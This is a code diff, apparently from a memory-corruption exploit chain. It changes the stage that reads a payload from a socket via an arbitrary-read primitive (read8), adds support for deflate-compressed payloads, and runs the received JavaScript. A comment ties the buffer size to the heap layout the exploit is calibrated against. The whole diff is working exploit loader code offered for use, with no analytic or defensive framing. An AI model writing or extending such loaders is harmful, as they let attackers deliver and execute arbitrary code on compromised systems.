@@ -1445,12 +1445,41 @@
                         }
                         badConns = 0;
 
-                        const bytes = new Array(total_read);
-                        for (let i = 0; i < total_read; i++) {
-                            bytes[i] = Number(read8(payload_buf + BigInt(i)));
+                        // The body starts with a format byte: 0 = JS text,
+                        // 1 = raw deflate. Compression is what lets the
+                        // payload grow without growing the startup buffer --
+                        // and the buffer's size is part of the heap the
+                        // exploit is calibrated against.
+                        const format = Number(read8(payload_buf));
+                        const bodyLen = total_read - 1;
+                        const bytes = new Array(bodyLen);
+                        for (let i = 0; i < bodyLen; i++) {
+                            bytes[i] = Number(read8(payload_buf + BigInt(1 + i)));
                         }
 
-                        const js_code = bytes_to_string(bytes);
+                        let js_code;
+                        if (format === 1) {
+                            if (typeof inflate !== "function" ||
+                                typeof str !== "function") {
+                                await log("\u0012:compressed payload, but this " +
+                                    "build has no decoder");
+                                _log_socket_fd = null;
+                                close(client_fd);
+                                badConns++;
+                                if (badConns >= 3) break;
+                                continue;
+                            }
+                            js_code = str(inflate(bytes));
+                        } else if (format === 0) {
+                            js_code = bytes_to_string(bytes);
+                        } else {
+                            await log("\u0012:unknown payload format: " + format);
+                            _log_socket_fd = null;
+                            close(client_fd);
+                            badConns++;
+                            if (badConns >= 3) break;
+                            continue;
+                        }
 
                         await log("\u0010:Executing payload...");
                         try {
